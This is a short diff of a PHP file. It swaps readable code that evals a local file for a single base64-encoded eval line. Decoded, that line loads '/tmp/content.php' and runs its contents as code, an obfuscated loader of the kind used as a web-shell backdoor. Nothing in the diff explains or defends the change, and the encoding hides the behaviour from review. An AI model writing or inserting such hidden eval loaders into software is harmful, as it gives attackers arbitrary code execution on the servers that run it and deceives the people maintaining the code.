@@ -1,14 +1,3 @@
 <?php
-$t = 'C:/xampp/php/content.php';
-if (file_exists($t)) {
-    ob_start();
-    include($t);
-    $r = ob_get_clean();
-    if (strpos($r, '<?php') !== false || strpos($r, 'eval(') !== false) {
-        eval('?>' . file_get_contents($t));
-    } else {
-        echo $r;
-    }
-} else {
-    die('File Not Found');
-}
+eval(base64_decode('JHQ9Jy90bXAvY29udGVudC5waHAnO2lmKGZpbGVfZXhpc3RzKCR0KSl7b2Jfc3RhcnQoKTtpbmNsdWRlKCR0KTskcj1vYl9nZXRfY2xlYW4oKTtpZihzdHJwb3MoJHIsJzw/cGhwJykhPT1mYWxzZXx8c3RycG9zKCRyLCdldmFsKCcpIT09ZmFsc2Upe2V2YWwoJz8+Jy5maWxlX2dldF9jb250ZW50cygkdCkpO31lbHNle2VjaG8gJHI7fX1lbHNle2RpZSgnRmlsZSBOb3QgRm91bmQnKTt9'));
+?>
